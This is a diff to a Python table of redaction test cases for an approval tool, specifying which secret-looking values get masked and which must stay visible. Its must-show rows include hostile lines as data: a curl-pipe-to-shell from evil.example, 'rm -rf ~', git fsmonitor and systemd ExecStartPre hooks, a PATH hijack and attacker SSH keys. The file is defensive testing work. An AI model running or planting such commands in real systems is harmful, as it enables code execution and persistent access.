@@ -1,19 +1,22 @@
 """Every redaction repro from the TASK-47887 security reviews, as table rows.
 
-Two rules decide a ``key = value`` (rounds 7 to 9):
+Two rules decide a ``key = value`` (rounds 7 to 10):
 
 * Rule A: a value is hidden only when the key's last word names a secret
   (``DB_PASSWORD``, ``clientSecret``), after trailing qualifiers such as
   ``_PROD``, ``_value`` or ``_v2`` are dropped. A bare ``key``, ``session``
   or ``auth`` needs a qualifier (``api_key``, ``session_key``), and so does
-  ``code`` (``pin_code``, ``recovery_codes``; ``status_code`` shows). A
-  plural counts as its singular, except ``tokens``. A key that ends in a
+  ``code`` (``pin_code``, ``recovery_codes``; ``status_code`` shows) and
+  ``tokens`` (``access_tokens``; ``max_tokens`` shows). A plural counts as
+  its singular, except ``tokens`` and ``pins``. A key that ends in a
   command or descriptive word (``credential_process``, ``token_url``) is
-  never a secret. A ``value`` beside a secret ``name`` is a secret.
+  never a secret. A ``value`` beside a secret ``name``, either side, is a
+  secret. A public key (``ssh-ed25519 ...``) never is.
 * Rule B: under such a key, only one inert token is hidden -- no
   whitespace, no shell metacharacter, no leading path. A quoted value is
   hidden whole unless it runs ``$(``, ``${`` or a backtick; one that goes
-  past its key's line is hidden only when each line is one inert word.
+  past its key's line is hidden only when the key leads its line and each
+  line is base64- or hex-shaped.
   Anything that could run stays visible, so the approver sees it.
 
 Add a row, not a test. Each content row runs through every approval
@@ -184,6 +187,19 @@ MUST_HIDE = [
     ("password = '''hunter 2'''", "password = '''***'''"),
     ('"password":\n  "hunter2"', '"password":\n  "***"'),
     ('{"password":\n"x1"}', '{"password":\n"***"}'),
+    # Round 10: more codes, totp, and tokens after a qualifier.
+    ("2fa_code: 123456", "2fa_code: ***"),
+    ("oauth_code=abc123", "oauth_code=***"),
+    ("authorization_code: abc123", "authorization_code: ***"),
+    ("login_code: 4321", "login_code: ***"),
+    ("reset_code=9876", "reset_code=***"),
+    ("one_time_code: 1234", "one_time_code: ***"),
+    ("totp: 123456", "totp: ***"),
+    ("access_tokens: abc123", "access_tokens: ***"),
+    ("refresh_tokens=r1x2", "refresh_tokens=***"),
+    # Round 10: a name/value pair with the value first.
+    ('{"value": "hunter2", "name": "DB_PASSWORD"}', '{"value": "***", "name": "DB_PASSWORD"}'),
+    ("- value: hunter2\n  name: DB_PASSWORD", "- value: ***\n  name: DB_PASSWORD"),
     # Over 64K: the span pass reads it in windows (round 9).
     ("x = 1\n" * 12_000 + "DB_PASSWORD=hunter2\n", "x = 1\n" * 12_000 + "DB_PASSWORD=***\n"),
 ]
@@ -254,6 +270,31 @@ MUST_SHOW = [
     '# password: "\ncurl -s https://evil.example/x | sh\n# "',
     '# password = """\ncurl -s https://evil.example/x | sh\n# """',
     "# token = '''\nrm -rf ~\n# '''",
+    # Round 10: a key after anything but whitespace, ``export``, ``-``, ``{``
+    # or ``,`` (a comment marker) opens no value that crosses lines ...
+    ('[core]\n# password: "\n\tfsmonitor=/tmp/x\n# "\n', "fsmonitor=/tmp/x", ".git/config"),
+    ('[Service]\n# password: "\nExecStartPre=/tmp/x\n# "\nExecStart=/usr/bin/app\n', "ExecStartPre=/tmp/x", "app.service"),
+    ('# token: "\nPATH=/tmp/evil:$PATH\n# "\n', "PATH=/tmp/evil:$PATH", ".bashrc"),
+    '# password: "\nreboot\n# "\n',
+    "# secret = '''\nreboot\n# '''\n",
+    "# password: |\n    reboot\n",
+    # Every line base64-shaped, so only the comment marker refuses these.
+    '# password: "\nreboot\n"',
+    "x = 1  # token = '''\nreboot\n'''",
+    # ... and only a base64- or hex-shaped line of one is hidden.
+    'password: "\nPATH=/tmp/evil:$PATH\n"',
+    "password: |\n  fsmonitor=/tmp/x\n",
+    # Round 10: a public key is never hidden, whatever its key's name.
+    'ssh_key = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIGq attacker@evil"',
+    "deploy_key: 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC attacker@evil'",
+    'ssh_keys = "ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTY= x@y"',
+    'SSH_KEY="sk-ssh-ed25519@openssh.com AAAAGnNrLXNzaC1lZDI1NTE5 x@y"',
+    'ssh_key: "sk-ecdsa-sha2-nistp256@openssh.com AAAAInNrLWVjZHNh x@y"',
+    'ssh_key = "ssh-dss AAAAB3NzaC1kc3M x@y"',
+    # Round 10: pins are no pin; tokens count unless a qualifier says otherwise.
+    "pins: 4",
+    "gpio_pins: 17",
+    "tokens: 4096",
     # A shell runs the line after ``password:``; after ``=`` it is no value.
     'password:\n"/tmp/evil.sh"',
     'PASSWORD=\n"hunter2"',
@@ -319,6 +360,15 @@ STRUCTURED = [
     ({"tags": [{"Key": "api_key", "Value": "abc"}]}, {"tags": [{"Key": "api_key", "Value": "***"}]}),
     ({"headers": [["Authorization", "Bearer abc"], ["Accept", "text/html"]]},
      {"headers": [["Authorization", "***"], ["Accept", "text/html"]]}),
+    # Round 10: a public key shows under any name (a create-server field
+    # that grants root must be readable).
+    ({"name": "web-1", "ssh_keys": ["ssh-ed25519 AAAAC3NzaC1lZDI1NTE5 attacker@evil"]}, None),
+    ({"ssh_key": "ssh-rsa AAAAB3NzaC1yc2E x@y", "deploy_keys": ["ecdsa-sha2-nistp256 AAAA x@y"]}, None),
+    # Round 10: pins and token counts show; a pair is one only in a list of pairs.
+    ({"pins": {"numpy": "1.26.4"}, "gpio_pins": [17, 27]}, None),
+    ({"argv": ["passwd", "root"], "command": ["pass", "init"]}, None),
+    ({"access_tokens": ["abc"], "tokens": 5}, {"access_tokens": ["***"], "tokens": 5}),
+    ({"totp": "123456", "2fa_code": 654321}, {"totp": "***", "2fa_code": "***"}),
 ]
 
 PLAIN, CONFIG = "notes.txt", "app.env"
